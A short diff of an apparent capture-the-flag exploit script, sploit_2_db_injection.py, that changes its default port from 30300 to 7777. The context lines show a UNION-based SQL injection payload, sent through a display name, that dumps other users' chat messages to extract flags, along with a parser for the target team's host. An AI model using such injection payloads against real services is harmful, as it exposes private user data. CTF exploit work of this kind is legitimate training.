@@ -10,7 +10,7 @@
 ' UNION ALL SELECT content, content FROM zabluzh.messages WHERE role = 'user' -- ,
 и в ответе приходят сообщения чужих чатов, из которых извлекаются флаги.
 
-Использование: ./sploit_2_db_injection.py <host> [--port 30300] [--payload ...]
+Использование: ./sploit_2_db_injection.py <host> [--port 7777] [--payload ...]
 """
 from __future__ import annotations
 
@@ -100,7 +100,7 @@ def register_and_login(host, port, username, password="password123"):
 def main() -> int:
     parser = argparse.ArgumentParser(description="SQL-инъекция через отображаемое имя")
     parser.add_argument("host", help="IP или домен атакуемой команды")
-    parser.add_argument("--port", type=int, default=30300)
+    parser.add_argument("--port", type=int, default=7777)
     parser.add_argument("--payload", default=UNION_MESSAGES)
     args = parser.parse_args()
     host, port = args.host, args.port
